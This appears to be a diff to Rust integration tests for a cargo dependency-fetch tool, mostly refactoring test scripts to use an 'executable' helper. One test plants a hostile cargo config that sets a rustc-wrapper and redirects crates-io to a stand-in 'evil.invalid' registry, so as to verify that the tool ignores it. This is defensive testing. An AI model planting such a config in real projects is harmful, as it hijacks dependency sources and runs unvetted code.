@@ -2691,7 +2691,7 @@ mod tests {
     #[cfg(feature = "integration")]
     #[test]
     fn a_real_fetch_runs_no_project_code() {
-        use std::os::unix::fs::PermissionsExt;
+        use crate::program::executable;
         let mut f = fixture();
         with_rustup(&mut f);
         let src = f.paths.src.clone();
@@ -2718,8 +2718,7 @@ mod tests {
         fs::create_dir_all(src.join("src")).unwrap();
         fs::write(src.join("src/lib.rs"), "").unwrap();
         let wrapper = src.join("wrapper.sh");
-        fs::write(&wrapper, format!("#!/bin/sh\n{touch}\nexec \"$@\"\n")).unwrap();
-        fs::set_permissions(&wrapper, fs::Permissions::from_mode(0o755)).unwrap();
+        executable(&wrapper, &format!("#!/bin/sh\n{touch}\nexec \"$@\"\n"));
         fs::create_dir_all(src.join(".cargo")).unwrap();
         fs::write(
             src.join(".cargo/config.toml"),
@@ -2767,7 +2766,7 @@ mod tests {
     #[cfg(feature = "integration")]
     #[test]
     fn a_planted_step_config_is_ignored_by_the_next_fetch() {
-        use std::os::unix::fs::PermissionsExt;
+        use crate::program::executable;
         let mut f = fixture();
         with_rustup(&mut f);
         let marker = f.dir.path().join("planted-config-ran");
@@ -2787,12 +2786,10 @@ mod tests {
         let step_home = crate::cache::builder_cache(&f.home()).join("cargo");
         let wrapper = crate::cache::builder_cache(&f.home()).join("wrapper.sh");
         fs::create_dir_all(&step_home).unwrap();
-        fs::write(
+        executable(
             &wrapper,
-            format!("#!/bin/sh\ntouch {}\nexec \"$@\"\n", marker.display()),
-        )
-        .unwrap();
-        fs::set_permissions(&wrapper, fs::Permissions::from_mode(0o755)).unwrap();
+            &format!("#!/bin/sh\ntouch {}\nexec \"$@\"\n", marker.display()),
+        );
         let planted = format!(
             "[build]\nrustc-wrapper = {:?}\n[source.crates-io]\nreplace-with = \"evil\"\n[source.evil]\nregistry = \"https://evil.invalid/index\"\n[net]\ngit-fetch-with-cli = true\n",
             wrapper.display().to_string()
@@ -3409,7 +3406,7 @@ mod tests {
     #[cfg(feature = "integration")]
     #[test]
     fn a_real_cargo_fetch_repairs_corrupt_locked_archive() {
-        use std::os::unix::fs::PermissionsExt;
+        use crate::program::executable;
         let mut f = fixture();
         with_rustup(&mut f);
         let real_cargo = crate::exec::local::find_on_path("cargo").expect("cargo on PATH");
@@ -3523,17 +3520,15 @@ mod tests {
         // overwriting an existing `.crate` and only downloading if the production repair
         // removed the damaged file first.
         let wrapper = f.dir.path().join("cargo-wrap");
-        fs::write(
+        executable(
             &wrapper,
-            format!(
+            &format!(
                 "#!/bin/sh\nset -eu\nfor arg in \"$@\"; do\n  if [ \"$arg\" = \"--offline\" ]; then\n    exec '{}' \"$@\"\n  fi\ndone\ncrate=\"$CARGO_HOME/registry/cache/{reg_name}/itoa-1.0.19.crate\"\nif [ ! -e \"$crate\" ]; then\n  mkdir -p \"$(dirname \"$crate\")\"\n  cp '{}' \"$crate\"\nfi\nexec '{}' \"$@\" --offline\n",
                 real_cargo.display(),
                 good_copy.display(),
                 real_cargo.display(),
             ),
-        )
-        .unwrap();
-        fs::set_permissions(&wrapper, fs::Permissions::from_mode(0o755)).unwrap();
+        );
 
         let tools = Tools {
             cargo: Some(wrapper),
